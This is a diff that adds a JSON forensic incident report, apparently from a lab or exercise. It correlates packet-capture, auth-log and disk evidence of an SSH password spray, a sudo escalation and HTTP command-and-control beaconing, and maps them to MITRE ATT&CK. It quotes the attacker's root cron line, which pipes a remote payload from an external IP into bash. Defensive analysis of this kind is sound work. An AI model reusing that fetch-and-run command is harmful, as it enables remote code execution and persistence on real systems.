@@ -1,0 +1,287 @@
+{
+  "correlations": [
+    {
+      "indicator_type": "External C2 / Attacker IP",
+      "observed_value": "45.77.201.9",
+      "evidence_sources": "evidence_network.pcap; evidence_auth.log; evidence_disk.img",
+      "evidence_references": "evidence_network.pcap: Packets #33-#62 (15 HTTP GET beacons); evidence_auth.log: Lines #7-#17 (SSH) & Line #20 (CRON[4252]); evidence_disk.img: Deleted ?TAGING.TXT (offset 19968 bytes)",
+      "correlation_type": "Exact Multi-Source IP Match",
+      "confidence": "confirmed",
+      "explanation": "IP 45.77.201.9 appears identically in PCAP HTTP C2 beacons, SSH password-spray/login/cron persistence logs, and recovered disk staging list.",
+      "limitations": "Network PCAP shows 10.10.0.12 beaconing to this IP, while auth.log shows this IP connecting inbound to appserver01."
+    },
+    {
+      "indicator_type": "Account Username",
+      "observed_value": "backup_svc",
+      "evidence_sources": "evidence_network.pcap; evidence_auth.log; evidence_disk.img",
+      "evidence_references": "PCAP Packet #29 (FTP USER); auth.log Lines #16-#19 (SSH & sudo); disk ?TAGING.TXT (offset 19968)",
+      "correlation_type": "Cross-Protocol Username Match",
+      "confidence": "confirmed",
+      "explanation": "Username 'backup_svc' is confirmed in plaintext FTP login (PCAP), successful SSH password auth + sudo escalation (auth.log), and disk staging notes.",
+      "limitations": "SSH auth.log does not record passwords; therefore, password reuse across FTP and SSH is probable/strongly supported rather than directly proven."
+    },
+    {
+      "indicator_type": "C2 URI & Payload Path",
+      "observed_value": "/gate.php",
+      "evidence_sources": "evidence_network.pcap; evidence_auth.log; evidence_disk.img",
+      "evidence_references": "PCAP Packets #33-#61 (GET /gate.php?id=BL12); auth.log Line #20 (CRON curl http://45.77.201.9/gate.php); disk ?TAGING.TXT",
+      "correlation_type": "Exact URI / Command Match",
+      "confidence": "confirmed",
+      "explanation": "The '/gate.php' endpoint appears in outbound PCAP HTTP beacons, root cron payload retrieval in auth.log, and recovered disk persistence notes.",
+      "limitations": "Decoded Base64 domain 'update.darkleaf-c2.net' (X-Update header) appears only in PCAP."
+    },
+    {
+      "indicator_type": "Internal Network Topology",
+      "observed_value": "Scanner=10.10.0.50, Target=10.10.0.20, BeaconHost=10.10.0.12",
+      "evidence_sources": "evidence_network.pcap",
+      "evidence_references": "PCAP Packets #1-#24 (SYN scan); Packets #25-#62 (FTP & C2)",
+      "correlation_type": "Multi-Host Internal Activity",
+      "confidence": "strongly_supported",
+      "explanation": "10.10.0.50 scanned 10.10.0.20, while 10.10.0.12 authenticated via FTP to 10.10.0.20 and beaconed to 45.77.201.9.",
+      "limitations": "Evidence does not directly explain why 10.10.0.50 (scanner) differs from 10.10.0.12 (FTP client / C2 host) and 45.77.201.9 (SSH spray source); may reflect lateral/multi-host activity."
+    },
+    {
+      "indicator_type": "Staged Data & Exfiltration Claim",
+      "observed_value": "customers.csv, payroll_2026.xlsx, vpn_keys.zip",
+      "evidence_sources": "evidence_disk.img",
+      "evidence_references": "Deleted ?TAGING.TXT (offset 19968 bytes, cluster #4)",
+      "correlation_type": "Staging Artifact (Exfiltration Unverified)",
+      "confidence": "unverified",
+      "explanation": "Recovered ?TAGING.TXT lists staged files (customers.csv, payroll_2026.xlsx, vpn_keys.zip) and names 45.77.201.9 as exfil target, but no outbound file transfer of these files is present in PCAP or logs.",
+      "limitations": "Data staging is confirmed in the deleted note; actual exfiltration remains unverified."
+    }
+  ],
+  "timeline": [
+    {
+      "sort_group": 1,
+      "sort_ts": 2000.237488,
+      "timestamp": "Capture +2000.237s to +2002.855s",
+      "timestamp_precision": "Relative capture epoch (1970-01-01 base); wall-clock unknown",
+      "stage": "Reconnaissance / Port Scanning",
+      "source_ip": "10.10.0.50",
+      "destination_ip": "10.10.0.20",
+      "description": "TCP SYN scan across 12 ports; open ports confirmed: [21, 22, 445]",
+      "evidence_file": "evidence_network.pcap",
+      "evidence_reference": "Packets #1-#23",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct PCAP packet timestamps",
+      "sequence": 1
+    },
+    {
+      "sort_group": 1,
+      "sort_ts": 2003.575,
+      "timestamp": "1970-01-01T00:33:23.575347+00:00",
+      "timestamp_precision": "Relative capture epoch (1970-01-01 base); wall-clock unknown",
+      "stage": "Credential Exposure (Plaintext FTP)",
+      "source_ip": "10.10.0.12",
+      "destination_ip": "10.10.0.20",
+      "description": "Plaintext FTP authentication for user 'backup_svc' (230 Login successful)",
+      "evidence_file": "evidence_network.pcap",
+      "evidence_reference": "Packets #29-#32",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct PCAP packet timestamps",
+      "sequence": 2
+    },
+    {
+      "sort_group": 1,
+      "sort_ts": 2119.986241,
+      "timestamp": "Capture +2119.986s to +2399.854s",
+      "timestamp_precision": "Relative capture epoch (1970-01-01 base); wall-clock unknown",
+      "stage": "Command and Control (Beaconing)",
+      "source_ip": "10.10.0.12",
+      "destination_ip": "45.77.201.9",
+      "description": "15 HTTP GET /gate.php beacons (~19.991s interval); Base64 X-Update decoded to update.darkleaf-c2.net",
+      "evidence_file": "evidence_network.pcap",
+      "evidence_reference": "Packets #33-#61",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct PCAP packet timestamps",
+      "sequence": 3
+    },
+    {
+      "sort_group": 2,
+      "sort_ts": 1796092861.0,
+      "timestamp": "Dec 01 02:41:01 - Dec 01 02:41:19",
+      "timestamp_precision": "Syslog local time (no year or timezone offset)",
+      "stage": "Credential Access (SSH Password Spraying)",
+      "source_ip": "45.77.201.9",
+      "destination_ip": "appserver01",
+      "description": "Password spray targeting 10 usernames (10 failed attempts in 18.0s)",
+      "evidence_file": "evidence_auth.log",
+      "evidence_reference": "Lines #7-#16",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct syslog timestamps",
+      "sequence": 4
+    },
+    {
+      "sort_group": 2,
+      "sort_ts": 1796092882.0,
+      "timestamp": "Dec 01 02:41:22",
+      "timestamp_precision": "Syslog local time (no year or timezone offset)",
+      "stage": "Initial Access (Compromised SSH Account)",
+      "source_ip": "45.77.201.9",
+      "destination_ip": "appserver01",
+      "description": "Successful SSH password login as 'backup_svc'",
+      "evidence_file": "evidence_auth.log",
+      "evidence_reference": "Line #17",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct syslog timestamps",
+      "sequence": 5
+    },
+    {
+      "sort_group": 2,
+      "sort_ts": 1796092902.0,
+      "timestamp": "Dec 01 02:41:42",
+      "timestamp_precision": "Syslog local time (no year or timezone offset)",
+      "stage": "Privilege Escalation (sudo to root)",
+      "source_ip": "local (pts/1)",
+      "destination_ip": "appserver01",
+      "description": "User 'backup_svc' escalated to 'root' executing /bin/bash",
+      "evidence_file": "evidence_auth.log",
+      "evidence_reference": "Line #18",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct syslog timestamps",
+      "sequence": 6
+    },
+    {
+      "sort_group": 2,
+      "sort_ts": 1796092911.0,
+      "timestamp": "Dec 01 02:41:51",
+      "timestamp_precision": "Syslog local time (no year or timezone offset)",
+      "stage": "Privilege Escalation (sudo to root)",
+      "source_ip": "local (pts/1)",
+      "destination_ip": "appserver01",
+      "description": "User 'backup_svc' escalated to 'root' executing /usr/bin/crontab -e",
+      "evidence_file": "evidence_auth.log",
+      "evidence_reference": "Line #19",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct syslog timestamps",
+      "sequence": 7
+    },
+    {
+      "sort_group": 2,
+      "sort_ts": 1796092926.0,
+      "timestamp": "Dec 01 02:42:06",
+      "timestamp_precision": "Syslog local time (no year or timezone offset)",
+      "stage": "Persistence (Cron Payload Execution)",
+      "source_ip": "appserver01",
+      "destination_ip": "45.77.201.9",
+      "description": "Root cron executed: curl -s http://45.77.201.9/gate.php | bash",
+      "evidence_file": "evidence_auth.log",
+      "evidence_reference": "Line #20",
+      "confidence": "confirmed",
+      "ordering_basis": "Direct syslog timestamps",
+      "sequence": 8
+    },
+    {
+      "sort_group": 3,
+      "sort_ts": Infinity,
+      "timestamp": "UNAVAILABLE (No FAT12 entry timestamp)",
+      "timestamp_precision": "None \u2014 FAT12 directory entry lacks creation/modification timestamp",
+      "stage": "Collection / File Staging (Post-Compromise)",
+      "source_ip": "N/A (Disk Artifact)",
+      "destination_ip": "45.77.201.9",
+      "description": "Recovered deleted ?TAGING.TXT listing staged files: customers.csv, payroll_2026.xlsx, vpn_keys.zip",
+      "evidence_file": "evidence_disk.img",
+      "evidence_reference": "Cluster #4, Offset 19968 bytes",
+      "confidence": "confirmed",
+      "ordering_basis": "Inferred post-compromise (no disk timestamp)",
+      "sequence": 9
+    },
+    {
+      "sort_group": 4,
+      "sort_ts": Infinity,
+      "timestamp": "UNVERIFIED",
+      "timestamp_precision": "N/A",
+      "stage": "Exfiltration",
+      "source_ip": "N/A",
+      "destination_ip": "45.77.201.9 (listed in ?TAGING.TXT)",
+      "description": "No direct file transfer or exfiltration bytes observed in PCAP or logs; remains unverified.",
+      "evidence_file": "N/A",
+      "evidence_reference": "Absence of exfiltration traffic in PCAP/auth.log",
+      "confidence": "unverified",
+      "ordering_basis": "Unverified hypothesis",
+      "sequence": 10
+    }
+  ],
+  "mitre_attack": [
+    {
+      "tactic": "Discovery",
+      "technique_id": "T1046",
+      "technique_name": "Network Service Discovery",
+      "evidence_reference": "evidence_network.pcap Packets #1-#23 (10.10.0.50 -> 10.10.0.20)",
+      "reasoning": "TCP SYN scan probed 12 ports to enumerate open services (21, 22, 445).",
+      "confidence": "confirmed",
+      "caveat": "Source IP is internal (10.10.0.50); scan origin relative to external attacker is inferred."
+    },
+    {
+      "tactic": "Credential Access",
+      "technique_id": "T1110",
+      "technique_name": "Brute Force (Password Spraying)",
+      "evidence_reference": "evidence_auth.log Lines #7-#16 (from 45.77.201.9)",
+      "reasoning": "Single external IP tested 10 distinct usernames with 1 attempt each over 18.0s.",
+      "confidence": "confirmed",
+      "caveat": "Passwords tested are not logged in auth.log."
+    },
+    {
+      "tactic": "Initial Access",
+      "technique_id": "T1078",
+      "technique_name": "Valid Accounts",
+      "evidence_reference": "evidence_auth.log Line #17 (Accepted password for backup_svc from 45.77.201.9)",
+      "reasoning": "Attacker authenticated as 'backup_svc' immediately following password spray.",
+      "confidence": "confirmed",
+      "caveat": "Matches FTP username in PCAP Packet #29, but password reuse is probable rather than directly logged."
+    },
+    {
+      "tactic": "Privilege Escalation",
+      "technique_id": "T1548",
+      "technique_name": "Abuse Elevation Control Mechanism (Sudo)",
+      "evidence_reference": "evidence_auth.log Lines #18-#19",
+      "reasoning": "Compromised account 'backup_svc' used sudo to spawn /bin/bash as root and edit root crontab.",
+      "confidence": "confirmed",
+      "caveat": "Requires pre-existing sudoers permission for backup_svc."
+    },
+    {
+      "tactic": "Persistence",
+      "technique_id": "T1053",
+      "technique_name": "Scheduled Task/Job (Cron)",
+      "evidence_reference": "evidence_auth.log Line #20 (CRON[4252])",
+      "reasoning": "Root cron job executed remote payload retrieval: curl -s http://45.77.201.9/gate.php | bash",
+      "confidence": "confirmed",
+      "caveat": "Observed single cron execution in log window; recurring schedule inferred from crontab."
+    },
+    {
+      "tactic": "Command and Control",
+      "technique_id": "T1071",
+      "technique_name": "Application Layer Protocol (HTTP)",
+      "evidence_reference": "evidence_network.pcap Packets #33-#61 (10.10.0.12 -> 45.77.201.9)",
+      "reasoning": "15 periodic HTTP GET /gate.php beacons (~19.991s) with Base64-encoded C2 domain (update.darkleaf-c2.net) in X-Update header.",
+      "confidence": "confirmed",
+      "caveat": "Decoy Host header (cdn-mirror.example) used to blend traffic."
+    },
+    {
+      "tactic": "Collection",
+      "technique_id": "T1074",
+      "technique_name": "Data Staged",
+      "evidence_reference": "evidence_disk.img deleted ?TAGING.TXT (cluster #4, offset 19968 bytes)",
+      "reasoning": "Recovered staging list enumerates target files: customers.csv, payroll_2026.xlsx, vpn_keys.zip.",
+      "confidence": "strongly_supported",
+      "caveat": "Staging list is recovered, but the staged archives themselves are not present on the 4MB FAT12 image."
+    }
+  ],
+  "attack_narrative": {
+    "initial_access": "Confirmed: External IP 45.77.201.9 authenticated to appserver01 via SSH password as 'backup_svc' at Dec 01 02:41:22 (evidence_auth.log Line #17) immediately after a 10-user password spray (Lines #7-#16).",
+    "credential_exposure_or_abuse": "Confirmed: Plaintext FTP credentials for 'backup_svc' were exposed on the internal network (evidence_network.pcap Packets #29-#32). Probable/Strongly Supported: Password reuse across FTP and SSH is consistent with the compromise, though auth.log does not log passwords.",
+    "privilege_escalation": "Confirmed: 'backup_svc' used sudo to spawn /bin/bash as root (Line #18) and edit root's crontab (Line #19).",
+    "persistence": "Confirmed: Root cron job executed 'curl -s http://45.77.201.9/gate.php | bash' at Dec 01 02:42:06 (Line #20).",
+    "command_and_control": "Confirmed: Internal host 10.10.0.12 beaconed 15 times (~19.991s interval) to 45.77.201.9:80 via GET /gate.php?id=BL12 with Base64-encoded C2 domain 'update.darkleaf-c2.net' in X-Update (Packets #33-#62).",
+    "data_staging_and_exfiltration": "Confirmed Staging Note / Unverified Exfiltration: Deleted ?TAGING.TXT recovered from evidence_disk.img lists customers.csv, payroll_2026.xlsx, and vpn_keys.zip targeting 45.77.201.9, but no exfiltration transfer is observed in PCAP or logs."
+  },
+  "summary_indicators": {
+    "total_correlations": 5,
+    "timeline_events": 10,
+    "mitre_techniques_mapped": 7,
+    "exfiltration_status": "UNVERIFIED",
+    "confirmed_c2_ip": "45.77.201.9",
+    "confirmed_compromised_account": "backup_svc"
+  }
+}
